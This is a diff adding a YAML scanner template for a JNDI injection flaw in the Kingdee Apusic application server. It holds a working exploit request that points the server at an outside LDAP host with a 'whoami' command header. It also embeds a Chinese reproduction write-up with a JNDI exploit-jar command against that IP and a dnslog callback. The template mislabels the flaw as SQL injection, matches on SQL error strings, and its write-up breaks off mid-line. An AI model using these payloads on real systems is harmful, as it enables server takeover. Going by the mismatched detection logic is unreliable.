@@ -1,0 +1,144 @@
+Id:
+VulnIde: 'vuln-Tss-5203'
+Name: '金蝶Apusic应用服务器(中间件)loadTreeJNDI注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/appmonitor//protect/jndi/loadTree'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 6.2) AppleWebKit/532.1 (KHTML, like Gecko) Chrome/41.0.887.0 Safari/532.1
+      Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+      Content-type: application/x-www-form-urlencoded
+      cmd: whoami
+    PostData: |-
+      jndiName=ldap://172.245.154.22:1389/zdsghu
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】金蝶Apusic应用服务器(中间件)loadTreeJNDI注入漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E金蝶 Apusic应用服务器(中间件) loadTree JNDI注入漏洞%3C/h1%3E
+  %3Ch1%3E一、漏洞简介%3C/h1%3E
+  %3Cp%3E金蝶Apusic应用服务器是国内第一个通过J2EE测试认证的应用服务器，全球第四家获得JavaEE 5.0认证授权的产品，完全实现J2EE等企业计算相关的工业规范及标准代码简洁优化，具备了数据持久性、事务完整性、消息传输的可靠性、集群功能的高可用性、以及跨平台的支持等特点。金蝶Apusic应用服务器存在JNDI注入漏洞，攻击者可利用该漏洞获取服务器控制权限。%3C/p%3E
+  %3Ch1%3E二、影响版本%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3E金蝶Apusic应用服务器%3C/li%3E
+  %3C/ul%3E
+  %3Ch1%3E三、资产测绘%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3Ehunterapp.name="Apusic 金蝶天燕 Server"&&web.title=="Welcome to Apusic Application Server"%3C/li%3E
+  %3Cli%3E特征%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530746358502.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E四、漏洞复现%3C/h1%3E
+  %3Col%3E
+  %3Cli%3E获取dns%3C/li%3E
+  %3C/ol%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eid0369.dnslog.cn
+  %3C/pre%3E
+  %3Col start="2"%3E
+  %3Cli%3E将JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar上传到vps%3C/li%3E
+  %3C/ol%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ejava -jar JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar -A 172.245.154.22 -C "ping id0369.dnslog.cn"
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530747633445.png" alt="image"%3E%3C/p%3E
+  %3Col start="3"%3E
+  %3Cli%3E漏洞利用%3C/li%3E
+  %3C/ol%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /ap
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-7744）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107744
+  https://www.yuque.com/xiaokp7/ocvun2/zar3d5w3xyrq5o11
+  https://www.yuque.com/xiaokp7/ocvun2/zar3d5w3xyrq5o11%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718530746358502.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶Apusic应用服务器(中间件)loadTreeJNDI注入漏洞
+    Description: |
+      【语料描述】金蝶Apusic应用服务器(中间件)loadTreeJNDI注入漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E金蝶 Apusic应用服务器(中间件) loadTree JNDI注入漏洞%3C/h1%3E
+      %3Ch1%3E一、漏洞简介%3C/h1%3E
+      %3Cp%3E金蝶Apusic应用服务器是国内第一个通过J2EE测试认证的应用服务器，全球第四家获得JavaEE 5.0认证授权的产品，完全实现J2EE等企业计算相关的工业规范及标准代码简洁优化，具备了数据持久性、事务完整性、消息传输的可靠性、集群功能的高可用性、以及跨平台的支持等特点。金蝶Apusic应用服务器存在JNDI注入漏洞，攻击者可利用该漏洞获取服务器控制权限。%3C/p%3E
+      %3Ch1%3E二、影响版本%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3E金蝶Apusic应用服务器%3C/li%3E
+      %3C/ul%3E
+      %3Ch1%3E三、资产测绘%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3Ehunterapp.name="Apusic 金蝶天燕 Server"&&web.title=="Welcome to Apusic Application Server"%3C/li%3E
+      %3Cli%3E特征%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530746358502.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E四、漏洞复现%3C/h1%3E
+      %3Col%3E
+      %3Cli%3E获取dns%3C/li%3E
+      %3C/ol%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eid0369.dnslog.cn
+      %3C/pre%3E
+      %3Col start="2"%3E
+      %3Cli%3E将JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar上传到vps%3C/li%3E
+      %3C/ol%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ejava -jar JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar -A 172.245.154.22 -C "ping id0369.dnslog.cn"
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530747633445.png" alt="image"%3E%3C/p%3E
+      %3Col start="3"%3E
+      %3Cli%3E漏洞利用%3C/li%3E
+      %3C/ol%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /ap
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-7744）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-7744)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-7744). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
